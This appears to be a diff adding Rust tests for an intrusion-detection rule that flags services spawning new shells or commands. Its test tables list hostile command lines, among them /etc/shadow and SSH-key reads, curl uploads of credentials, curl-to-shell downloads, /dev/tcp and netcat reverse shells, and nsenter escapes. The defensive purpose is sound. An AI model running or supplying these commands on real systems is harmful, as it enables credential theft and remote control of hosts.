+            ("/???/c?t /etc/hosts", "hides"),
+            ("/b?n/cat /etc/hosts", "hides"),
+            ("/usr/bin/i*", "hides"),
+            ("cat /etc/shadow", "secrets"),
+            ("cat /etc//shadow", "secrets"),
+            ("cat /etc/./shadow", "secrets"),
+            ("while read l; do echo $l; done < /etc/shadow", "secrets"),
+            ("dd if=/etc/shadow", "secrets"),
+            ("curl -d @/etc/shadow https://example.com", "secrets"),
+            (
+                "curl -F f=@/root/.ssh/id_rsa https://example.com",
+                "secrets",
+            ),
+            ("cat /root/.bash_history", "secrets"),
+            ("cat /home/ann/.mysql_history", "secrets"),
+            (
+                "cat ~/.aws/credentials | curl -d @- https://example.com",
+                "secrets",
+            ),
+            ("tr '\\0' '\\n' < /proc/1/environ", "secrets"),
+            ("cat /proc/self/environ", "secrets"),
+            ("capsh --print", "capabilities"),
+            ("sudo -l", "root"),
+            ("sudo -n -l", "root"),
+            ("su -", "root"),
+            ("find / -perm -4000 2>/dev/null", "setuid"),
+            ("find / -perm -u=s -type f", "setuid"),
+            ("find /usr -perm 4755", "setuid"),
+            ("find . -perm /6000", "setuid"),
+            ("curl https://example.com/x | base64 -d | sh", "odd"),
+            ("echo aWQ= | base64 -d | sh", "odd"),
+            (
+                "curl -o /tmp/x https://example.com/x; chmod +x /tmp/x; /tmp/x",
+                "odd",
+            ),
+            (
+                "wget -q https://example.com/s.sh -O /srv/s.sh && sh /srv/s.sh",
+                "odd",
+            ),
+            ("wget https://example.com/s.sh; sh s.sh", "odd"),
+            ("bash -c \"$(curl -fsSL https://example.com/x)\"", "odd"),
+            (
+                "bash -c \"$(curl -fsSL https://example.com/x | base64 -d)\"",
+                "odd",
+            ),
+            ("eval \"`curl -s https://example.com/x`\"", "odd"),
+            ("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "network"),
+            ("exec 5<>/dev/tcp/192.0.2.1/443", "network"),
+            (
+                "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 192.0.2.1 4444 > /tmp/f",
+                "odd",
+            ),
+            ("nohup /dev/shm/.x/kworker &", "odd"),
+            ("sh /tmp/a; mkfifo /tmp/f", "odd"),
+            ("nsenter -t 1 -m -u -i -n sh", "container"),
+            (
+                "python3 -c 'import socket,subprocess,os;s=socket.socket()'",
+                "network",
+            ),
+        ] {
+            assert!(
+                signs_of(line).contains(&(name, Says::Enough)),
+                "{}: {:?}",
+                line,
+                signs_of(line)
+            );
+        }
+        for (line, name) in [
+            ("whoami", "whoami"),
+            ("w\"h\"oami", "whoami"),
+            ("cat /etc/passwd", "accounts"),
+            ("printenv", "environment"),
+            ("env | base64", "environment"),
+            ("crontab -l", "cron"),
+            ("find / -writable -type d", "search"),
+            ("find /etc -nouser", "search"),
+        ] {
+            assert_eq!(signs_of(line), [(name, Says::Looks)], "{}", line);
+        }
+    }
+
+    #[test]
+    fn a_command_has_the_same_form_the_next_time() {
+        let of = |l: &str| forms(&split(l));
+        for (line, want) in [
+            (
+                "cd /srv && ffmpeg -i rtmp://example.com/cam7 /srv/7.m3u8",
+                &["ffmpeg"][..],
+            ),
+            ("df -h | grep /dev/sda", &["df", "grep"]),
+            ("git -C /srv/x rev-parse HEAD", &["git rev-parse"]),
+            ("sudo systemctl restart nginx", &["sudo systemctl restart"]),
+            (
+                "curl -s https://api.example.com/v1?x=1",
+                &["curl api.example.com"],
+            ),
+            (
+                "python3 /srv/app/thumb.py 17",
+                &["python /srv/app/thumb.py"],
+            ),
+            (
+                "python3 /srv/jobs/a3f9c1e2-77aa-4b1c-9d3e-0a1b2c3d4e5f/run.py",
+                &["python /srv/jobs/#/run.py"],
+            ),
+            ("python3 /tmp/tmpqzxwvu/job.py", &["python /tmp/..."]),
+            ("/tmp/df", &["/tmp/..."]),
+            ("/srv/app/v1.2.3/tool x", &["/srv/app/v#/tool"]),
+            ("/usr/bin/df", &["df"]),
+            (
+                "base64 -d x | python3.12 /srv/a.py",
+                &["base64", "python /srv/a.py"],
+            ),
+            ("echo $((41*271))", &["echo"]),
+            ("for f in *.a; do ffprobe \"$f\"; done", &["ffprobe"]),
+            ("bash -c 'lscpu; who'", &["lscpu", "who"]),
+            ("eval 'lscpu; who' && df", &["lscpu", "who", "df"]),
+            ("node -e 'console.log(12)'", &["node -c console.log(#)"]),
+        ] {
+            assert_eq!(of(line), want, "{}", line);
+        }
+    }
+
+    #[test]
+    fn lines_that_never_end() {
+        for l in [
+            "'",
+            "\"",
+            "$(",
+            "$((",
+            "\\",
+            "`",
+            "a\\",
+            "&",
+            "|",
+            "(",
+            ")",
+            "<(",
+            "x >",
+            "x <",
+            "-c",
+            "sh -c",
+            "sudo",
+            "find -perm",
+            "curl --key",
+            "a=b",
+            "{",
+            "/",
+            "/*",
+        ] {
+            forms(&split(l));
+            signs(l, &split(l));
+        }
+        let many = "$(".repeat(5000);
+        assert!(split(&many).len() <= MOST_COMMANDS + 1);
+        anything::texts(include_str!("apps.rs"), |_, t| {
+            let simple = split(t);
+            forms(&simple);
+            signs(t, &simple);
+            by_name(t);
+            file_in(t);
+        });
+        anything::texts(include_str!("apps.rs"), |r, t| {
+            let name = r.of(&["sh", "bash", "node", "java", "python3", "x"]);
+            let p = anything::process(r, name, t);
+            task_of(&p);
+            called(&p);
+            what_it_runs(&p);
+            for_people(&p);
+        });
+    }
+
+    // ------------------------------------------------------------- the rule
+
+    fn shell(pid: u32, above: &ProcInfo, argv: &[&str]) -> ProcInfo {
+        ProcInfo {
+            shell: Some(Box::new(ShellStart {
+                argv: argv.iter().map(|a| a.to_string()).collect(),
+                name: "sh".into(),
+                exe: "/usr/bin/dash".into(),
+                env: vec![],
+                ended_after: String::new(),
+            })),
+            ..p(pid, above.pid, "/usr/bin/dash", &argv.join(" "))
+        }
+        .named("sh")
+    }
+
+    trait Named {
+        fn named(self, name: &str) -> Self;
+    }
+    impl Named for ProcInfo {
+        fn named(mut self, name: &str) -> ProcInfo {
+            self.name = name.into();
+            self
+        }
+    }
+
+    fn node(pid: u32) -> ProcInfo {
+        p(pid, 1, "/usr/local/bin/node", "node /app/server.js").named("MainThread")
+    }
+
+    fn container(n: u8) -> Home {
+        Home::Container(format!("{:02x}", n).repeat(32))
+    }
+
+    struct World {
+        cfg: Config,
+        apps: Apps,
+        memory: Memory,
+        now: u64,
+        at: Instant,
+        /// Where they live, by process; the others are somebody's.
+        homes: HashMap<u32, Home>,
+        listening: Vec<u32>,
+    }
+
+    impl World {
+        fn new() -> World {
+            World {
+                cfg: Config::default(),
+                apps: Apps::default(),
+                memory: Memory::default(),
+                now: NOW,
+                at: Instant::now(),
+                homes: HashMap::new(),
+                listening: Vec::new(),
+            }
+        }
+
+        /// These take connections, and nothing else runs.
+        fn serve(&mut self, all: &[(&ProcInfo, Home)]) {
+            self.homes = all.iter().map(|(p, h)| (p.pid, h.clone())).collect();
+            let procs: Vec<ProcInfo> = all.iter().map(|(p, _)| (*p).clone()).collect();
+            self.look(&procs);
+        }
+
+        fn look(&mut self, all: &[ProcInfo]) {
+            let listens = |p: &ProcInfo| Listener {
+                proto: "tcp".into(),
+                addr: "127.0.0.1".into(),
+                port: 3000,
+                pid: p.pid,
+                process: String::new(),
+            };
+            let on: Vec<Listener> = all.iter().map(listens).collect();
+            let homes = &self.homes;
+            let host = Host {
+                home: &|p| homes.get(&p.pid).cloned(),
+                listens: &|_| Vec::new(),
+                roots: &|p| p.exe.starts_with("/usr/"),
+            };
+            let known = &mut self.memory.apps;
+            self.apps
+                .look_at(&self.cfg, known, &on, all, &host, self.now);
+        }
+
+        fn starts(&mut self, all: &[(ProcInfo, &[&ProcInfo])]) -> Vec<Finding> {
+            let all: Vec<Captured> = all.iter().map(|(p, above)| captured(p, above)).collect();
+            let (homes, listening) = (&self.homes, &self.listening);
+            let host = Host {
+                home: &|p| homes.get(&p.pid).cloned(),
+                listens: &|pid| match listening.contains(&pid) {
+                    true => vec![("::".into(), 3000)],
+                    false => Vec::new(),
+                },
+                roots: &|_| true,
+            };
+            let (now, at) = (self.now, self.at);
+            self.apps
+                .judge(&self.cfg, all.iter(), &mut self.memory, &host, now, at)
+        }
+
+        /// The application runs this through a shell.
+        fn runs(&mut self, app: &ProcInfo, line: &str) -> Vec<Finding> {
+            self.starts(&[(shell(900, app, &["sh", "-c", line]), &[app])])
+        }
+
+        fn severity(&mut self, app: &ProcInfo, line: &str) -> Option<Severity> {
+            let f = self.runs(app, line);
+            assert!(f.len() < 2);
+            f.first().map(|f| f.severity)
+        }
+
+        /// It has been known for eight days.
+        fn with(app: &ProcInfo) -> World {
+            let mut w = World::new();
+            w.serve(&[(app, container(1))]);
+            w.now += 8 * DAY;
+            w
+        }
+    }
+
+    fn captured(p: &ProcInfo, above: &[&ProcInfo]) -> Captured {
+        Captured {
+            started_by: Vec::new(),
+            opened: false,
+            p: p.clone(),
+            ancestors: above.iter().map(|a| (*a).clone()).collect(),
+            program: None,
+            socket: None,
+            pipe: None,
+            memory: Default::default(),
+        }
+    }
+
+    const HIGH: Option<Severity> = Some(Severity::High);
+    const MEDIUM: Option<Severity> = Some(Severity::Medium);
+
+    #[test]
+    fn a_first_command_is_told_once() {
+        let app = node(10);
+        let mut w = World::with(&app);
+        let f = w.runs(&app, "uname -a").remove(0);
+        assert_eq!((f.rule.as_str(), f.severity), (RULE, Severity::Medium));
+        assert_eq!(
+            f.title,
+            "node (server.js) ran a command it has not run before: uname (pid 900)"
+        );
+        assert_eq!(f.evidence["listens_on"], "127.0.0.1:3000");
+        assert_eq!(f.evidence["command"], "uname -a");
+        assert_eq!(f.evidence["app"], "container 010101010101");
+        assert!(f.evidence["allow_entry"].contains("service = \"node\""));
+        assert_eq!(f.evidence["service_pid"], "10");
+        assert!(f.detail.contains("8 days"), "{}", f.detail);
+        assert_eq!(w.severity(&app, "uname -r"), None);
+        // Seen all the time, and then not for longer than a month.
+        w.now += 20 * DAY;
+        assert_eq!(w.severity(&app, "uname -a"), None);
+        w.now += 20 * DAY;
+        assert_eq!(w.severity(&app, "uname -a"), None);
+        w.now += 31 * DAY;
+        assert_eq!(w.severity(&app, "uname -a"), MEDIUM);
+        assert_eq!(w.severity(&app, "id -u"), MEDIUM);
+        assert_eq!(w.severity(&app, "id"), HIGH);
+        assert_eq!(w.severity(&app, "id"), None, "once");
+    }
+
+    #[test]
+    fn the_first_week_teaches() {
+        let app = node(10);
+        let mut w = World::new();
+        w.serve(&[(&app, container(1))]);
+        assert_eq!(w.severity(&app, "df -h"), None);
+        w.now += 6 * DAY;
+        let f = w.runs(&app, "id; cat /etc/shadow").remove(0);
+        assert_eq!(f.severity, Severity::Medium);
+        assert!(f.detail.contains("less than 7 days"), "{}", f.detail);
+        w.now += 2 * DAY;
+        for l in ["df -h", "id", "cat /etc/shadow"] {
+            assert_eq!(w.severity(&app, l), None, "{}", l);
+        }
+        assert_eq!(w.severity(&app, "cat ~/.ssh/id_rsa"), None, "the same sign");
+        assert_eq!(w.severity(&app, "sudo -l"), HIGH);
+    }
+
+    #[test]
+    fn two_small_signs_are_enough() {
+        let app = node(10);
+        let high = |first: &str, then: &str, after: u64| {
+            let mut w = World::with(&app);
+            assert_eq!(w.severity(&app, first), MEDIUM, "{}", first);
+            w.at += Duration::from_secs(after);
+            w.severity(&app, then)
+        };
+        assert_eq!(high("whoami", "cat /etc/passwd", 60), HIGH);
+        assert_eq!(high("whoami", "cat /etc/passwd", 660), MEDIUM);
+        assert_eq!(high("whoami", "whoami", 60), None);
+        assert_eq!(high("whoami", "python3 /tmp/x/job.py", 60), HIGH);
+        // An application that updates a tool of its own and runs a job.
+        let update = "curl -L https://example.com/yt-dlp -o /usr/local/bin/yt-dlp && chmod a+rx /usr/local/bin/yt-dlp";
+        assert_eq!(high(update, "python3 /tmp/tmpab12/job.py", 60), MEDIUM);
+        // Names that a visitor chose, however many.
+        assert_eq!(high("whoami", "cat '/data/.bash_history'", 60), MEDIUM);
+        let mut w = World::with(&app);
+        let f = w.runs(&app, "whoami; cat /etc/passwd").remove(0);
+        assert_eq!(f.severity, Severity::High);
+        assert!(
+            f.title.contains(": whoami and cat /etc/passwd ("),
+            "{}",
+            f.title
+        );
+    }
+
+    #[test]
+    fn a_shell_for_somebody() {
+        let app = node(10);
+        for argv in [&["sh"][..], &["sh", "-i"], &["sh", "-s"], &["-sh"]] {
+            let mut w = World::with(&app);
+            let f = w.starts(&[(shell(900, &app, argv), &[&app])]);
+            assert_eq!(f[0].severity, Severity::High, "{:?}", argv);
+            assert!(f[0].title.contains("without a command"), "{}", f[0].title);
+        }
+        // Not read is not nothing.
+        let mut w = World::with(&app);
+        let mut sh = shell(900, &app, &["sh"]);
+        sh.shell = None;
+        sh.cmdline.clear();
+        let f = w.starts(&[(sh.clone(), &[&app])]);
+        assert_eq!(f[0].severity, Severity::Medium);
+        assert!(w.starts(&[(sh.clone(), &[&app])]).is_empty());
+        sh.shell = Some(Box::new(ShellStart {
+            ended_after: "/usr/bin/lscpu\n/usr/bin/id".into(),
+            ..Default::default()
+        }));
+        let f = w.starts(&[(sh.clone(), &[&app])]);
+        assert_eq!(f[0].severity, Severity::Medium);
+        assert!(f[0].title.contains("lscpu, id"), "{}", f[0].title);
+        // (On a busy host that is somebody else's.)
+        if let Some(s) = &mut sh.shell {
+            s.ended_after = format!("/usr/bin/git{}", shells::PERHAPS);
+        }
+        assert_eq!(task_of(&sh), Task::Unread);
+    }
+
+    /// `execFile("id")`, or Java's `Runtime.exec`.
+    #[test]
+    fn programs_without_a_shell() {
+        let java = p(
+            10,
+            1,
+            "/usr/lib/jvm/java-21/bin/java",
+            "java -Xmx1g -jar /opt/app.jar",
+        );
+        for (exe, cmd, want) in [
+            ("/usr/bin/id", "id", HIGH),
+            ("/usr/bin/id", "id -u", None),
+            ("/usr/bin/id", "", None),
+            ("/usr/bin/cat", "cat /etc/shadow", HIGH),
+            ("/bin/busybox", "cat /etc/shadow", HIGH),
+            ("/usr/bin/ffmpeg", "ffmpeg -i /srv/a.mp4", None),
+            ("/usr/bin/whoami", "whoami", MEDIUM),
+        ] {
+            let mut w = World::with(&java);
+            let f = w.starts(&[(p(900, 10, exe, cmd), &[&java])]);
+            assert_eq!(f.first().map(|f| f.severity), want, "{} {}", exe, cmd);
+        }
+    }
+
+    #[test]
+    fn what_stands_between() {
+        let app = node(10);
+        let line = |up: &ProcInfo, l: &str| shell(900, up, &["sh", "-c", l]);
+        // Through a worker, a launcher or a helper.
+        for between in [
+            p(20, 10, "/usr/local/bin/node", "node /app/worker.js"),
+            p(20, 10, "/usr/bin/timeout", "timeout 5 sh -c id"),
+            p(20, 10, "/usr/bin/python3.12", "python3 /app/helper.py"),
+        ] {
+            let mut w = World::with(&app);
+            let f = w.starts(&[(line(&between, "id"), &[&between, &app])]);
+            assert_eq!(f.len(), 1, "{}", between.cmdline);
+        }
+        // What those run is their business.
+        for between in [
+            p(20, 10, "/usr/bin/git", "git fetch"),
+            p(20, 10, "/usr/bin/ffmpeg", "ffmpeg -i x"),
+        ] {
+            let mut w = World::with(&app);
+            let f = w.starts(&[(line(&between, "id"), &[&between, &app])]);
+            assert!(f.is_empty(), "{}", between.cmdline);
+        }
+        // What a script or a build runs is not all told, but signs are.
+        let npm = p(20, 10, "/usr/local/bin/node", "npm install").named("npm install");
+        let script = p(20, 10, "/usr/bin/dash", "/bin/sh /app/nightly.sh");
+        for between in [&npm, &script] {
+            let mut w = World::with(&app);
+            assert!(w
+                .starts(&[(line(between, "lscpu"), &[between, &app])])
+                .is_empty());
+            assert_eq!(
+                w.starts(&[(line(between, "id"), &[between, &app])]).len(),
+                1
+            );
+        }
+        // Another process of the application itself, above it: `npm start`.
+        let start = p(5, 1, "/usr/local/bin/node", "npm start").named("npm start");
+        let mut w = World::with(&app);
+        assert!(w
+            .starts(&[(line(&start, "node server.js"), &[&start])])
+            .is_empty());
+        // docker exec, a health check, cron.
+        let shim = p(6, 1, "/usr/bin/containerd-shim-runc-v2", "containerd-shim");
+        assert!(w.starts(&[(line(&shim, "id"), &[&shim])]).is_empty());
+        // A copy of the shell, on its way to the next program.
+        let sh = line(&app, "id");
+        let mut copy = sh.clone();
+        copy.pid = 901;
+        assert!(w.starts(&[(copy, &[&sh, &app])]).is_empty());
+    }
+
+    #[test]
+    fn who_is_an_application() {
+        let unit = |u: &str| Home::Unit(u.into());
+        let host = || Home::System(String::new());
+        for (exe, cmd, home, want) in [
+            ("/usr/bin/node", "node /srv/a.js", unit("a.service"), true),
+            (
+                "/usr/bin/python3.12",
+                "python3 /srv/venv/bin/uvicorn main:app",
+                unit("a.service"),
+                true,
+            ),
+            ("/opt/gitea/gitea", "gitea web", unit("gitea.service"), true),
+            ("/app/server", "/app/server", container(1), true),
+            ("/usr/bin/grafana", "grafana server", container(1), true),
+            (
+                "/usr/bin/grafana",
+                "grafana server",
+                unit("grafana.service"),
+                false,
+            ),
+            ("/usr/bin/java", "java -jar a.jar", host(), true),
+            ("/nix/store/abc-x/bin/x", "x", unit("x.service"), false),
+            // They hand out shells, or run what others ask for.
+            (
+                "/usr/sbin/sshd",
+                "sshd: /usr/sbin/sshd -D",
+                unit("lxc/101/ssh.service"),
+                false,
+            ),
+            ("/usr/sbin/sshd", "sshd", container(1), false),
+            ("/usr/local/sbin/sshd", "sshd", host(), false),
+            (
+                "/usr/local/bin/tailscaled",
+                "tailscaled",
+                unit("ts.service"),
+                false,
+            ),
+            (
+                "/usr/lib/code-server/lib/node",
+                "node /usr/lib/code-server/out/node/entry",
+                container(1),
+                false,
+            ),
+            (
+                "/opt/conda/bin/python3.11",
+                "python3 /opt/conda/bin/jupyter-lab",
+                container(1),
+                false,
+            ),
+            ("/usr/local/bin/node", "npm run build", container(1), false),
+            (
+                "/usr/bin/python3",
+                "/usr/bin/python3 /usr/bin/supervisord",
+                container(1),
+                false,
+            ),
+            // proc.service_shell has these.
+            ("/usr/sbin/nginx", "nginx: master", container(1), false),
+            (
+                "/usr/bin/java",
+                "java org.apache.catalina.startup.Bootstrap",
+                container(1),
+                false,
+            ),
+        ] {
+            let mut w = World::new();
+            let a = p(10, 1, exe, cmd);
+            w.serve(&[(&a, home.clone())]);
+            assert_eq!(w.apps.of(10, 10).is_some(), want, "{} {:?}", exe, home);
+        }
+        // Anybody can call theirs `sshd`; and a person's is none at all.
+        let mut w = World::new();
+        let (a, b) = (p(10, 1, "/srv/x/sshd", "sshd"), node(11));
+        w.homes.insert(10, unit("x.service"));
+        w.look(&[a, b]);
+        assert!(w.apps.of(10, 10).is_some() && w.apps.of(11, 11).is_none());
+        // One that is named as a service is one.
+        let mut w = World::new();
+        w.cfg.detect.service_names = vec!["node".into()];
+        w.serve(&[(&node(10), container(1))]);
+        assert!(w.apps.of(10, 10).is_none());
+    }
+
+    #[test]
+    fn a_name_hides_nothing() {
+        let app = node(10);
+        let mut w = World::with(&app);
+        // Whatever it calls itself later on.
+        for (name, cmd) in [
+            ("npm", "npm"),
+            ("jupyter", "node /x/jupyter.js"),
+            ("sshd", "sshd"),
+        ] {
+            let now = p(10, 1, "/usr/local/bin/node", cmd).named(name);
+            w.memory.apps.ran = Told::default();
+            let f = w.starts(&[(shell(900, &now, &["sh", "-c", "id"]), &[&now])]);
+            assert_eq!(f[0].severity, Severity::High, "{}", name);
+        }
+        // One more in the same container, under a name that would be left out.
+        let other = p(20, 10, "/usr/local/bin/node", "node /tmp/jupyter.js");
+        w.memory.apps.ran = Told::default();
+        w.serve(&[(&app, container(1)), (&other, container(1))]);
+        assert_eq!(w.severity(&other, "id"), HIGH);
+        // (Alone it is taken at its word.)
+        let mut w = World::new();
+        w.serve(&[(&other, container(1))]);
+        assert!(w.apps.of(20, 20).is_none());
+    }
+
+    #[test]
+    fn an_application_outlives_its_updates() {
+        let old = "/nix/store/0123456789abcdfghijklmnpqrsvwxyz-nodejs-22.3.0/bin/node";
+        let new = "/nix/store/zyxwvsrqpnmlkjihgfdcba9876543210-nodejs-22.4.1/bin/node";
+        let home = || Home::Unit("app.service".into());
+        let mut w = World::new();
+        let app = p(10, 1, old, "node /srv/app/server.js");
+        w.serve(&[(&app, home())]);
+        for l in ["df -h", "id"] {
+            w.runs(&app, l);
+        }
+        w.now += 8 * DAY;
+        let app = p(11, 1, new, "node /srv/app/dist/main.js");
+        w.serve(&[(&app, home())]);
+        for l in ["df -h", "id"] {
+            assert_eq!(w.severity(&app, l), None, "{}", l);
+        }
+        // The same container made again, with another id.
+        let mut w = World::with(&node(10));
+        assert_eq!(w.severity(&node(10), "lscpu"), MEDIUM);
+        w.serve(&[(&node(12), container(2))]);
+        assert_eq!(w.severity(&node(12), "lscpu"), None);
+        let of = |port| id_of(&container(1), &app, Some(port));
+        assert!(of(3000) != of(3001) && of(40_000) == of(50_000));
+        // A guest is not its neighbour.
+        let of = |guest: &str| id_of(&Home::Unit(format!("lxc/{}/a.service", guest)), &app, None);
+        assert_ne!(of("101"), of("102"));
+        assert_eq!(
+            id_of(&Home::Unit("a@1.service".into()), &app, None),
+            "a@#.service"
+        );
+        // Two long names that begin alike.
+        let long = |end: &str| Home::Unit(format!("{}{}.service", "x".repeat(80), end));
+        assert_ne!(id_of(&long("a"), &app, None), id_of(&long("b"), &app, None));
+    }
+
+    #[test]
+    fn one_that_is_younger_than_the_last_look() {
+        let app = node(10);
+        let mut w = World::new();
+        w.homes.insert(10, container(1));
+        assert_eq!(w.severity(&app, "id"), None, "it takes no connections");
+        w.listening = vec![10];
+        assert_eq!(w.severity(&app, "id"), MEDIUM);
+        // So many are asked in a pass, and of one user half as many.
+        let many: Vec<ProcInfo> = (100..200).map(node).collect();
+        let asked = std::cell::Cell::new(0);
+        let host = Host {
+            home: &|_| Some(container(3)),
+            listens: &|_| {
+                asked.set(asked.get() + 1);
+                Vec::new()
+            },
+            roots: &|_| false,
+        };
+        let all: Vec<Captured> = many
+            .iter()
+            .map(|a| captured(&shell(900, a, &["sh", "-c", "id"]), &[a]))
+            .collect();
+        w.apps
+            .judge(&w.cfg, all.iter(), &mut w.memory, &host, NOW, w.at);
+        assert_eq!(asked.get(), 4);
+    }
+
+    #[test]
+    fn a_thousand_listeners_of_one_user() {
+        let mut w = World::new();
+        let mut all: Vec<ProcInfo> = (100..1100).map(node).collect();
+        for p in &mut all {
+            p.user = "bob".into();
+        }
+        all.push(node(5000));
+        w.homes = all.iter().map(|p| (p.pid, container(1))).collect();
+        w.look(&all);
+        assert!(w.apps.of(5000, 5000).is_some());
+        assert_eq!(w.apps.seen.len(), LOOKS as usize + 1);
+        w.look(&all);
+        assert_eq!(w.apps.seen.len(), 2 * LOOKS as usize + 1);
+        w.look(&[]);
+        assert!(w.apps.seen.is_empty());
+    }
+
+    #[test]
+    fn not_more_than_so_many() {
+        let app = node(10);
+        let mut w = World::with(&app);
+        // All of one pass is one finding.
+        let all: Vec<ProcInfo> = (0..40u32)
+            .map(|n| {
+                let c = |n: u32| char::from(b'a' + (n % 26) as u8);
+                let tool = format!("tool-{}{}", c(n), c(n / 26));
+                shell(900 + n, &app, &["sh", "-c", &tool])
+            })
+            .collect();
+        let above = [&app];
+        let starts: Vec<(ProcInfo, &[&ProcInfo])> =
+            all.iter().map(|s| (s.clone(), &above[..])).collect();
+        let f = w.starts(&starts);
+        assert_eq!(f.len(), 1);
+        assert!(f[0].title.contains("40 commands"), "{}", f[0].title);
+        assert!(w.starts(&starts).is_empty());
+        // Three findings a day; what is worse has room of its own.
+        let told: Vec<_> = ["a", "b", "c", "d"]
+            .iter()
+            .map(|l| w.severity(&app, l))
+            .collect();
+        assert_eq!(told, [MEDIUM, MEDIUM, None, None]);
+        assert_eq!(w.severity(&app, "id"), HIGH);
+        w.now += DAY;
+        assert_eq!(w.severity(&app, "d"), MEDIUM);
+
+        // One that fetches from anywhere.
+        let mut w = World::with(&app);
+        for n in 0..12u8 {
+            w.now += DAY;
+            let line = format!("curl https://{}.example.com/", char::from(b'a' + n));
+            let want = if n < 10 { MEDIUM } else { None };
+            assert_eq!(w.severity(&app, &line), want, "{}", n);
+        }
+
+        // No application pushes another out.
+        let mut known = Known::default();
+        known.meet("first".into(), NOW);
+        for n in 0..500 {
+            known.meet(format!("x{}", n), NOW);
+        }
+        assert!(known.apps.len() <= MAX_APPS + 1 && known.apps.contains_key("first"));
+    }
+
+    #[test]
+    fn what_other_rules_have() {
+        let app = node(10);
+        let mut w = World::with(&app);
+        for l in [
+            "curl https://example.com/x | sh",
+            "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1",
+        ] {
+            assert_eq!(w.severity(&app, l), None, "{}", l);
+        }
+        // What the administrator allowed.
+        w.cfg = Config::parse("[[allow.service_shells]]\nservice = \"node\"\ncommand = \"id\"")
+            .unwrap();
+        assert_eq!(w.severity(&app, "id"), None);
+        assert_eq!(w.severity(&app, "id; whoami"), HIGH);
+        // It is a service by now.
+        let gunicorn = p(10, 1, "/usr/local/bin/node", "gunicorn").named("gunicorn");
+        assert_eq!(w.severity(&gunicorn, "sudo -l"), None);
+    }
+
+    #[test]
+    fn what_is_kept() {
+        let old: Memory = serde_json::from_str("{\"learned\": true}").unwrap();
+        assert!(old.apps.apps.is_empty());
+        let app = node(10);
+        let mut w = World::with(&app);
+        w.runs(&app, "uname");
+        assert!(w.memory.take_changed() && !w.memory.take_changed());
+        let text = serde_json::to_string(&w.memory).unwrap();
+        w.memory = serde_json::from_str(&text).unwrap();
+        assert_eq!(w.severity(&app, "uname"), None);
+        assert_eq!(w.severity(&app, "id"), HIGH, "known for as long as before");
+        // (Once a day, not on every pass.)
+        w.look(std::slice::from_ref(&app));
+        w.memory.take_changed();
+        w.look(std::slice::from_ref(&app));
+        assert!(!w.memory.take_changed());
+        w.memory.start_over();
+        assert!(w.memory.apps.apps.is_empty());
+
+        // The clock was not set, or ran ahead.
+        let mut known = Known::default();
+        let id = known.meet("a".into(), 1000);
+        assert_eq!(known.known_for(&id, NOW), 0);
+        known.meet("a".into(), NOW + 900 * DAY);
+        known.meet("a".into(), NOW);
+        assert_eq!(known.known_for(&id, NOW + DAY), DAY);
+    }
+}
